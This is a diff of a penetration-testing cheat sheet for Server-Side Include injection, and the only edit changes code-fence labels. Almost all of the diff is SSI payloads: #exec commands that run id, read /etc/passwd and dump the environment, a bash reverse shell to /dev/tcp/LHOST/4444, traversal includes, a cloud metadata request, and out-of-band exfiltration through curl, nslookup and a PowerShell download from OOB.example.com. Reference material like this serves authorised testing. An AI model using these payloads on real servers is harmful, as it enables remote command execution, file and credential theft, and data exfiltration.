@@ -40,37 +40,37 @@ Server-Side Include injection occurs when input enters a document that the serve
 <summary>Detection</summary>
 
 {% code title="Apache/IIS" overflow="wrap" %}
-```text
+```html
 <!--#echo var="DATE_LOCAL" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#printenv -->
 ```
 {% endcode %}
 
 {% code title="Apache/IIS" overflow="wrap" %}
-```text
+```html
 <!--#echo var="DOCUMENT_NAME" -->
 ```
 {% endcode %}
 
 {% code title="Both" overflow="wrap" %}
-```text
+```html
 <!--#echo var="SERVER_SOFTWARE" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#config errmsg="SSI_ERR" --><!--#include virtual="/nonexistent" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#set var="x" value="1" --><!--#echo var="x" -->
 ```
 {% endcode %}
@@ -94,49 +94,49 @@ x<!--#echo var="HTTP_USER_AGENT" -->x
 <summary>Command Execution (#exec)</summary>
 
 {% code title="Apache/Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="id" -->
 ```
 {% endcode %}
 
 {% code title="Both" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="whoami" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="ls -la /" -->
 ```
 {% endcode %}
 
 {% code title="IIS/Windows" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="dir C:\\" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="cat /etc/passwd" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#exec cgi="/cgi-bin/script.sh" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="bash -i >& /dev/tcp/LHOST/4444 0>&1" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="id;uname -a;cat /etc/issue" -->
 ```
 {% endcode %}
@@ -148,37 +148,37 @@ x<!--#echo var="HTTP_USER_AGENT" -->x
 <summary>File Read &amp; Include (#include)</summary>
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include virtual="/etc/passwd" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include file="secret.txt" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#include file="../../../../etc/passwd" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include virtual="/cgi-bin/printenv" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include virtual="/server-status" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include virtual="http://169.254.169.254/latest/meta-data/" -->
 ```
 {% endcode %}
@@ -202,43 +202,43 @@ x<!--#echo var="HTTP_USER_AGENT" -->x
 <summary>Environment &amp; Variable Disclosure</summary>
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#echo var="DOCUMENT_ROOT" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#echo var="SCRIPT_FILENAME" -->
 ```
 {% endcode %}
 
 {% code title="Both" overflow="wrap" %}
-```text
+```html
 <!--#echo var="REMOTE_ADDR" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#echo var="QUERY_STRING_UNESCAPED" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#echo var="HTTP_COOKIE" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="env" -->
 ```
 {% endcode %}
 
 {% code title="IIS/Windows" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="set" -->
 ```
 {% endcode %}
@@ -250,37 +250,37 @@ x<!--#echo var="HTTP_USER_AGENT" -->x
 <summary>Blind &amp; Out-of-Band</summary>
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="sleep 10" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="ping -c 4 LHOST" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="nslookup `whoami`.OOB.example.com" -->
 ```
 {% endcode %}
 
 {% code title="Linux" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="curl http://OOB.example.com/$(id|base64)" -->
 ```
 {% endcode %}
 
 {% code title="Apache" overflow="wrap" %}
-```text
+```html
 <!--#include virtual="http://OOB.example.com/canary" -->
 ```
 {% endcode %}
 
 {% code title="IIS/Windows" overflow="wrap" %}
-```text
+```html
 <!--#exec cmd="powershell -c (New-Object Net.WebClient).DownloadString('http://OOB.example.com/c')" -->
 ```
 {% endcode %}
@@ -322,7 +322,7 @@ shell.shtml
 {% endcode %}
 
 {% code title="Bypass" overflow="wrap" %}
-```text
+```html
 <!--#exec	cmd="id"	-->
 ```
 {% endcode %}
